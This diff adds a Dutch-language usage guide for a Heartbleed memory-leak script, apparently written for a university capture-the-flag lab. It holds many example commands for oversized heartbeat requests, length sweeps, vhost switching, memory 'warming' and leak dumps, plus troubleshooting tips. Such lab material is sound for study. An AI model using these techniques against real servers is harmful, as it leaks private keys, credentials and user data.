@@ -1,0 +1,282 @@
+================================================================================
+ HEARTBLEED CLI — RUN- EN TESTGIDS
+================================================================================
+Dit bestand beschrijft ALLE manieren waarop je het herwerkte script kunt
+runnen, met uitleg per argument, voorbeeldcommando's, verwachte output en
+testscenario's (van quick-shot tot fuzzing en marker-detectie).
+
+--------------------------------------------------------------------------------
+ 0. VOORBEREIDING
+--------------------------------------------------------------------------------
+- Zorg dat Python 3.10+ actief is (het script gebruikt `str | None` syntax).
+- Installeer de dependency:
+      pip install cryptography
+- Bewaar het script als bv. `hb.py`.
+- Testconnectiviteit (optioneel):
+      nc -vz cns-test.idlab.uantwerpen.be 50021
+
+Exitcodes:
+  0  -> flag gevonden (of sweep zonder match eindigde met succes)
+  1  -> server accepteert geen enkele dlen / initiële fout
+
+--------------------------------------------------------------------------------
+ 1. ALLE ARGUMENTEN IN ÉÉN OVERZICHT
+--------------------------------------------------------------------------------
+--dlen N            Hartslag-payload lengte in bytes (0..65535).
+                    Als je dit opgeeft, wordt auto-detectie overgeslagen.
+--runs N            Aantal pogingen per SNI-sectie (default 200).
+                    Harvest stopt zodra de flag gevonden is.
+--sni HOST          SNI-hostname in ClientHello (default: HOST uit script).
+--payload STR       Extra payload-bytes in de hartslag-request (ASCII).
+--hex-payload       Interpreteer --payload als hexadecimale string.
+--log-prep          Uitgebreide logging (records, decrypts, 0x17 bodies).
+--no-auto           Sla auto-detectie over (gebruik default dlen=84).
+--dump N            Print de eerste N 0x18-antwoorden (ascii + hex).
+--sweep A:B         Test élke dlen in bereik A..B.
+--dump-ok           Print ascii+hex voor élke geslaagde dlen tijdens --sweep.
+
+--------------------------------------------------------------------------------
+ 2. QUICK START — ZOALS HET KORTE SCRIPT (1x proberen met 0xffff)
+--------------------------------------------------------------------------------
+python3 hb.py --dlen 65535 --runs 1
+
+Wat het doet:
+  - Splitst ClientHello + ClientKeyExchange in 1-byte TLS-records (cruciaal!).
+  - Stuurt hartslag-request met dlen = 0xffff (65535).
+  - Leest ALLE 0x18-records tot 3 + 65535 bytes binnen zijn.
+  - Print ">>> Match: cns{...}" als het lukt.
+
+Als de eerste poging faalt (kan gebeuren als de server niet deterministisch
+lekt), verhoog runs:
+      python3 hb.py --dlen 65535 --runs 30
+
+--------------------------------------------------------------------------------
+ 3. AUTO-DETECTIE — WAT IS DE MAXIMALE DLEN?
+--------------------------------------------------------------------------------
+python3 hb.py
+
+Werking:
+  - Binary search tussen 1 en 16384.
+  - Zodra de max gevonden is, worden harvest-runs gestart met die dlen.
+  - Verbose output:  dlen=NNN -> OK / fail
+
+Voor de meeste servers is max dlen rond 84-128 (vanwege de "split-record"
+beperking). Daarom stopt auto-detectie op 16384, NIET op 65535. Wil je 0xffff
+testen, geef dan expliciet --dlen 65535.
+
+--------------------------------------------------------------------------------
+ 4. HERHAALDE POGINGEN (FLAG LEAKKANS VERHOGEN)
+--------------------------------------------------------------------------------
+python3 hb.py --dlen 84 --runs 500
+
+Idee: als de server geheugen "rondschuift", kan de flag na meerdere
+verbindingen pas in het gelekte geheugen verschijnen. Harvest stopt bij de
+eerste match.
+
+Aanbevolen combinaties:
+  --dlen 84   --runs 300       (standaard, snel)
+  --dlen 128  --runs 300       (meer bytes per leak)
+  --dlen 4096 --runs 100       (grote leak, kans op crash groter)
+  --dlen 65535 --runs 5        (extreme leak, 1x per SNI)
+
+--------------------------------------------------------------------------------
+ 5. SNI VARIËREN — VERSCHILLENDE VHOSTS TESTEN
+--------------------------------------------------------------------------------
+python3 hb.py --dlen 84 --sni legacy.cns.local --runs 200
+python3 hb.py --dlen 84 --sni default --runs 200
+
+Standaard probeert het script:
+  1) SNI = HOST (default)           -> harvest default
+  2) SNI = legacy.cns.local         -> harvest legacy
+  3) prep_http + SNI=legacy.cns.local -> GET /flag
+
+Je kunt --sni gebruiken om een eigen hostname te forceren. Let op: de SNI
+moet wel door de server geaccepteerd worden (anders volgt een TLS alert).
+
+--------------------------------------------------------------------------------
+ 6. PAYLOAD INJECTEREN — MARKER-DETECTIE
+--------------------------------------------------------------------------------
+Het idee: zet een unieke string in je eigen hartslag-request. Als die string
+terugkomt in het antwoord, weet je dat je écht jouw request ziet (en niet
+"gewoon" gelekt geheugen van iemand anders).
+
+ASCII-payload:
+    python3 hb.py --dlen 200 --payload "MARKER1234567890" --runs 50 --dump 2
+
+Hex-payload (bv. voor binaire markers):
+    python3 hb.py --dlen 200 --payload "de ad be ef 01 02 03 04" \
+                  --hex-payload --runs 50 --dump 2
+
+Het script print dan:
+    payload_offset: 12 (0x0c)      <- jouw marker teruggevonden!
+    ascii: ...MARKER1234567890...
+
+Als payload_offset = -1, zit je marker niet in de leak — mogelijk heb je
+andere geheugen-regio's geraakt.
+
+--------------------------------------------------------------------------------
+ 7. SWEEP — SYSTEMATISCH ALLE DLENS TESTEN
+--------------------------------------------------------------------------------
+Klein bereik (snel):
+    python3 hb.py --sweep 1:100 --runs 1
+
+Groot bereik met dump van élke geslaagde dlen:
+    python3 hb.py --sweep 1:200 --runs 1 --dump-ok
+
+Waarom sweepen?
+  - Om te zien welke dlen de server accepteert (sommige dlen triggeren een
+    alert, andere niet).
+  - Om te detecteren of de flag bij een specifieke dlen "opeens" opduikt.
+  - Om de "kritieke grens" te vinden (bv. server reset bij dlen > 128).
+
+Output-vorm:
+    dlen= 84 -> OK (resp_len=199)
+    dlen= 85 -> OK (resp_len=200)
+    dlen= 99 -> fail / geen 0x18
+
+--------------------------------------------------------------------------------
+ 8. PREP_HTTP — FLAG IN SERVERGEHEUGEN "WARM MAKEN"
+--------------------------------------------------------------------------------
+De truc: stuur eerst een HTTP GET naar de server, waardoor de respons
+(inclusief eventuele flag) in het servergeheugen komt te staan. Daarna
+trigger je de Heartbleed-leak.
+
+Automatisch (in het script ingebouwd):
+    python3 hb.py --dlen 84 --runs 200
+    -> na de default/legacy harvests volgt automatisch:
+       prep_http = GET /flag HTTP/1.1
+       SNI = legacy.cns.local
+       runs = 100
+
+Expliciet via --log-prep + --sweep:
+    python3 hb.py --sweep 1:200 --log-prep --runs 1
+
+Wat je dan ziet in de logs:
+    [rec] ct=0x17 seq=2 len=187
+      [0x17 ascii] HTTP/1.1 200 OK...cns{...}...
+      [0x17 hex  ] 48545450...
+
+Belangrijk: de 0x17-response kan zelf al de flag bevatten — dan hoeft de
+Heartbleed-leak niet eens te lukken.
+
+--------------------------------------------------------------------------------
+ 9. VERBOSE LOGGING — VOOR DEBUGGING
+--------------------------------------------------------------------------------
+python3 hb.py --dlen 84 --runs 1 --log-prep
+
+Je ziet dan:
+  - [CCS] Server cipher geactiveerd; sseq gereset naar 0
+  - [rec] ct=0x16 seq=0 len=40        <- server Finished
+  - [rec] ct=0x18 seq=1 len=199       <- heartbeat reply
+  - [decrypt-err] ...                 <- als AAD/seq fout is
+  - [socket-err] ...                  <- timeouts
+  - [EOF]                             <- server sloot de verbinding
+
+Handig om te zien WAAR het misgaat:
+  - Geen [CCS]?           -> handshake faalde
+  - Geen [rec] ct=0x18?   -> hartslag-request werd niet geaccepteerd
+  - Veel decrypt-errors?  -> sseq loopt uit de pas (record verloren)
+
+--------------------------------------------------------------------------------
+10. DUMPEN — RAW LEAK INSPECTEREN
+--------------------------------------------------------------------------------
+Eerste N antwoorden printen (ascii + hex):
+    python3 hb.py --dlen 84 --runs 10 --dump 3
+
+Tijdens sweep (élke geslaagde dlen):
+    python3 hb.py --sweep 1:100 --dump-ok
+
+Voorbeeld-output:
+    [0x18 #1] [default] run 1 len=199 payload_len=0
+      ascii: ....cns{...}....   <- direct herkenbaar
+      hex  : 00 01 02 ...
+
+Wil je naar een bestand schrijven (net als het korte script's dump.bin):
+  Voeg in probe() toe vóór return:
+      open("dump.bin", "wb").write(res)
+  Of redirect shell-output:
+      python3 hb.py --dlen 65535 --runs 1 --dump 1 > dump.txt 2>&1
+
+--------------------------------------------------------------------------------
+11. COMBINATIES — KRACHTIGE TESTRECEPTEN
+--------------------------------------------------------------------------------
+
+[Recept A] "Snel en agressief" — 1x extreme leak, hoop op geluk:
+    python3 hb.py --dlen 65535 --runs 1 --dump 1
+
+[Recept B] "Systematisch" — sweep + dump alles:
+    python3 hb.py --sweep 1:256 --dump-ok --runs 1
+
+[Recept C] "Volume" — veel pogingen op een veilige dlen:
+    python3 hb.py --dlen 84 --runs 1000
+
+[Recept D] "Multi-vhost" — eigen SNI + prep_http:
+    python3 hb.py --dlen 84 --sni legacy.cns.local --runs 300 --log-prep
+
+[Recept E] "Marker-tracking" — bewijs dat je jouw request ziet:
+    python3 hb.py --dlen 200 --payload "AAAA...BBBB" --runs 50 --dump 5
+    -> kijk of payload_offset != -1
+
+[Recept F] "Alles tegelijk" (maximale info per run):
+    python3 hb.py --dlen 84 --runs 200 --dump 5 --log-prep
+
+[Recept G] "Fuzz-sweep met prep_http":
+    python3 hb.py --sweep 1:500 --log-prep --dump-ok --runs 1
+
+--------------------------------------------------------------------------------
+12. FLAG-FORMATEN & REGEX
+--------------------------------------------------------------------------------
+Het script gebruikt:
+    FLAG_RE = rb"cns\{[^}\r\n]{1,200}\}"
+
+Dat vangt bv.:
+    cns{test_flag_123}
+    cns{a-very-long-flag-with-dashes}
+    cns{}    (leeg — komt zelden voor, dan matchen we niets)
+
+Wil je een breder patroon (bv. ook CTF{...}, flag{...}) testen? Pas dan
+FLAG_RE aan:
+    FLAG_RE = rb"(?:cns|CTF|flag)\{[^}\r\n]{1,200}\}"
+
+--------------------------------------------------------------------------------
+13. WAT ALS HET NIET LUKT?
+--------------------------------------------------------------------------------
+Symptoom: "Geen match gevonden" ondanks meerdere runs.
+  1) Test met --log-prep om te zien of 0x18-records überhaupt binnenkomen.
+  2) Verlaag dlen (bv. --dlen 1). Als dat faalt: server accepteert geen
+     hartslag (extensie wellicht disabled).
+  3) Test --dlen 65535 (extreme leak, sommige servers resetten pas dan).
+  4) Probeer --sni legacy.cns.local. De flag zit mogelijk in een andere vhost.
+  5) Test met --sweep 1:64 --dump-ok om te zien of de server wel iets terugstuurt.
+
+Symptoom: "Alert: 02 28" (handshake_failure) tijdens handshake.
+  - SNI onbekend. Gebruik default of een geldige vhost.
+
+Symptoom: "EOF pre-SHD" (ServerHelloDone nooit bereikt).
+  - Server sluit vroegtijdig. Meestal rate-limiting. Even wachten.
+
+Symptoom: veel decrypt-errors in --log-prep.
+  - sseq raakt uit de pas (een record verloren). Oplossing: nieuwe verbinding
+    (het script doet dat automatisch per run).
+
+--------------------------------------------------------------------------------
+14. SNELLE CHEATSHEET
+--------------------------------------------------------------------------------
+Doel                                    Commando
+--------------------------------------- -----------------------------------------
+Zoals kort script (0xffff, 1x)          --dlen 65535 --runs 1
+Auto-detect max dlen                    (geen args)
+Herhaalde pogingen default              --dlen 84 --runs 300
+Alternatieve SNI                        --dlen 84 --sni legacy.cns.local
+Payload-marker injecteren               --dlen 200 --payload "XYZ" --dump 5
+Hex-payload                             --dlen 200 --payload "deadbeef" --hex-payload
+Range testen                            --sweep 1:200 --runs 1
+Alles dumpen tijdens sweep              --sweep 1:200 --dump-ok
+Debug logging                           --log-prep
+Raw leak printen                        --dump 3
+Prep-HTTP forceren                      --log-prep (via sweep) of standaardflow
+Alles tegelijk (max info)               --dlen 84 --runs 200 --dump 5 --log-prep
+
+================================================================================
+ EINDE GIDS
+================================================================================
